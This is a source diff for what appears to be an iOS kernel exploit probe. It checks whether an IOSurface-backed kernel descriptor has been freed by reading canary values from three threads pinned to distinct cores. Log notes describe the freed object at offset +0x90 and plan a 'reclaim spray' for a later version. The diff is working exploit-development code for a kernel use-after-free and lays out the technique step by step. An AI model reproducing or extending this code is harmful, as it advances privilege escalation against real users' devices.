@@ -56,6 +56,8 @@ typedef uint32_t (*IOSurfGetID_t)(IOSurfaceRef);
 typedef void *(*IOSurfBase_t)(IOSurfaceRef, uint32_t, void **);
 typedef void *(*IOSurfLock_t)(IOSurfaceRef, uint32_t);
 
+/* thread affinity comes from the public mach/thread_policy.h — no local decls */
+
 /* guarded fault plumbing */
 static sigjmp_buf p191_jmp;
 static volatile int p191_in = 0;
@@ -260,26 +262,55 @@ static void p191_guards(void) {
     L([NSString stringWithFormat:@"sel27 replace kr=0x%x (0xe00002c2=size mismatch, "
       @"0=installed+released)", kr3]);
 
-    /* ---- L4: the oracle — guarded canary re-read ---- */
+    /* ---- L4: the oracle — guarded canary re-read, CROSS-CORE ----
+       27.x TLB flushes are unreliable (kfd physrw_pte in-source note + the
+       QAIC writeup): a single core's re-read can show a stale view. Read
+       from three threads pinned to distinct cores via thread affinity. */
     SYNC();
     if (base) {
-        volatile uint32_t *r = (volatile uint32_t *)base;
-        uint32_t v0 = 0, vN = 0; BOOL ok = NO;
-        if (sigsetjmp(p191_jmp, 1) == 0) {
-            p191_in = 1; v0 = r[0]; vN = r[0x4000/4 - 1]; p191_in = 0; ok = YES;
-        } else { p191_in = 0; }
+        kern_return_t (*tPolicy)(thread_act_t, thread_policy_flavor_t,
+                                 thread_policy_t, mach_msg_type_number_t) =
+            (kern_return_t (*)(thread_act_t, thread_policy_flavor_t,
+                               thread_policy_t, mach_msg_type_number_t))
+            dlsym(dlopen("/System/Library/Frameworks/System.framework/Versions/B/System", RTLD_NOW),
+                  "thread_policy_set");
+        if (!tPolicy) tPolicy = (kern_return_t (*)(thread_act_t, thread_policy_flavor_t,
+                               thread_policy_t, mach_msg_type_number_t))
+            dlsym(RTLD_DEFAULT, "thread_policy_set");
         uint32_t e0 = 0xC0DEC0DEu, eN = 0xC0DEC0DEu ^ 0xFFF;
-        if (ok) {
-            if (v0 == e0 && vN == eN)
-                L(@"re-read: CANARIES INTACT — no free visible through this mapping "
-                  @"(the pager may hold the pages)");
-            else
-                L([NSString stringWithFormat:@"re-read: CONTENT CHANGED 0x%08x/0x%08x "
-                   @"(expected 0x%08x/0x%08x) — the mapping no longer holds our canaries",
-                   v0, vN, e0, eN]);
-        } else {
-            L(@"re-read TRAPPED — the mapping died with the release");
+        __block int intact = 0, changed = 0, trapped = 0;
+        struct p191_core { volatile uint32_t v0, vN; int st; };
+        __block struct p191_core p191_res[3] = { { 0, 0, 0 }, { 0, 0, 0 }, { 0, 0, 0 } };
+        dispatch_apply(3, dispatch_get_global_queue(QOS_CLASS_USER_INITIATED, 0),
+                       ^(size_t idx) {
+            thread_act_t self = mach_thread_self();
+            if (tPolicy) {
+                struct thread_affinity_policy ap;
+                memset(&ap, 0, sizeof ap);
+                ap.affinity_is_set = TRUE;
+                ap.tag = (integer_t)idx;
+                tPolicy(self, THREAD_AFFINITY_POLICY, (thread_policy_t)&ap,
+                        THREAD_AFFINITY_POLICY_COUNT);
+            }
+            volatile uint32_t *r = (volatile uint32_t *)base;
+            struct p191_core *out = &p191_res[idx];
+            if (sigsetjmp(p191_jmp, 1) == 0) {
+                p191_in = 1;
+                out->v0 = r[0]; out->vN = r[0x4000/4 - 1];
+                p191_in = 0; out->st = 0;
+            } else { p191_in = 0; out->st = 1; }
+        });
+        for (int i = 0; i < 3; i++) {
+            if (p191_res[i].st) { trapped++; continue; }
+            if (p191_res[i].v0 == e0 && p191_res[i].vN == eN) intact++;
+            else changed++;
+            L([NSString stringWithFormat:@"core %d re-read: 0x%08x/0x%08x", i,
+               p191_res[i].v0, p191_res[i].vN]);
         }
+        L([NSString stringWithFormat:@"oracle: intact=%d changed=%d trapped=%d "
+          @"(intact on ALL cores = no free visible; ANY changed core = stale mapping; "
+          @"mixed = TLB inconsistency — re-read is mandatory law on 27.x)",
+          intact, changed, trapped]);
     }
     L(@"L4 note: freed object = the kernel-side backing descriptor at +0x90 "
       @"(released, +0x88 cleared unwalked). v2 adds the reclaim spray after a "
